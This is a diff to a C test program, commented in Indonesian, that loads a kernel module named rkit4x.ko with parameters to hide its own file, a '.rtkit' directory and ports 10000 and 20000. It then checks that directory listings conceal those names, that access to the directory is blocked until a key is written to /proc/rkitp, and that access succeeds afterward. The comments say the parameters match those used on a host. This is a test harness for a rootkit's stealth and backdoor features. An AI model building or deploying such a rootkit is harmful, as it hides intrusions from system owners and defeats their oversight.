@@ -13,11 +13,13 @@
  *     padahal target ada -> itulah pembeda yang dipakai tes ini
  *
  * Urutan tes (output ke console serial):
- *   1. finit_module /rkit4x.ko         -> load sukses?
+ *   1. finit_module /rkit4x.ko hide=".rtkit,rkit4x.ko" hideport="10000,20000"
+ *      -> load sukses? (param = PERSIS yang dipakai di host)
  *   2. baca /dev/kmsg (pesan l4x)      -> init module jalan?
  *   3. mkdir /.rtkit                    -> sukses (tak di-hook)
  *   4. open /.rtkit/f O_CREAT TANPA auth-> EFAULT = DIBLOKIR (dir ada!)
  *   5. chdir /.rtkit TANPA auth         -> EFAULT = DIBLOKIR
+ *   5b.getdents: hide nama bekerja?     -> ".rtkit" & "rkit4x.ko" tak terlihat
  *   6. auth: tulis "key <hex32>" /proc/rkitp
  *   7. open /.rtkit/f O_CREAT DENGAN auth -> fd>=0 = LOLOS
  *   8. unlink /.rtkit/f DENGAN auth      -> rc=0 = LOLOS (file terhapus)
@@ -29,6 +31,7 @@
  * Build: gcc -static -o init init.c
  */
 #define _GNU_SOURCE
+#include <dirent.h>
 #include <errno.h>
 #include <fcntl.h>
 #include <stdio.h>
@@ -65,6 +68,26 @@ static int rfile(const char *p, char *b, int n)
 		r = 0;
 	b[r] = '\0';
 	return r;
+}
+
+/* 1 = nama terlihat di listing, 0 = tersembunyi, -1 = dir tak terbuka */
+static int dir_has(const char *dir, const char *name)
+{
+	DIR *d = opendir(dir);
+	struct dirent *e;
+	int found = -1;
+
+	if (!d)
+		return -1;
+	found = 0;
+	while ((e = readdir(d))) {
+		if (!strcmp(e->d_name, name)) {
+			found = 1;
+			break;
+		}
+	}
+	closedir(d);
+	return found;
 }
 
 static void check(const char *name, int ok)
@@ -117,7 +140,8 @@ int main(void)
 		goto out;
 	}
 	errno = 0;
-	rc = syscall(__NR_finit_module, fd, "", 0);
+	rc = syscall(__NR_finit_module, fd,
+		     "hide=.rtkit,rkit4x.ko hideport=10000,20000", 0);
 	e = errno;
 	close(fd);
 	printf("LOAD rc=%ld errno=%d (%s)\n", rc, e, rc ? strerror(e) : "ok");
@@ -154,6 +178,26 @@ int main(void)
 	check("block_chdir_noauth", rc < 0 && (e == EFAULT || e == ENOENT));
 	if (rc == 0)
 		chdir("/");
+
+	/* 5b. getdents — hide nama (tanpa auth, path /testdir tak terlindungi) */
+	mkdir("/testdir", 0700);
+	fd = creat("/testdir/rkit4x.ko", 0600);
+	if (fd >= 0)
+		close(fd);
+	fd = creat("/testdir/other.txt", 0600);
+	if (fd >= 0)
+		close(fd);
+	{
+		int a = dir_has("/testdir", "rkit4x.ko");
+		int b = dir_has("/testdir", "other.txt");
+		int c = dir_has("/", ".rtkit");
+
+		printf("GETDENTS ko=%d other=%d rtkit=%d (1=lihat,0=sembunyi)\n",
+		       a, b, c);
+		check("getdents_hide_ko", a == 0);
+		check("getdents_show_other", b == 1);
+		check("getdents_hide_rtkit", c == 0);
+	}
 
 	/* 6. auth */
 	wfile("/proc/rkitp", KEY);
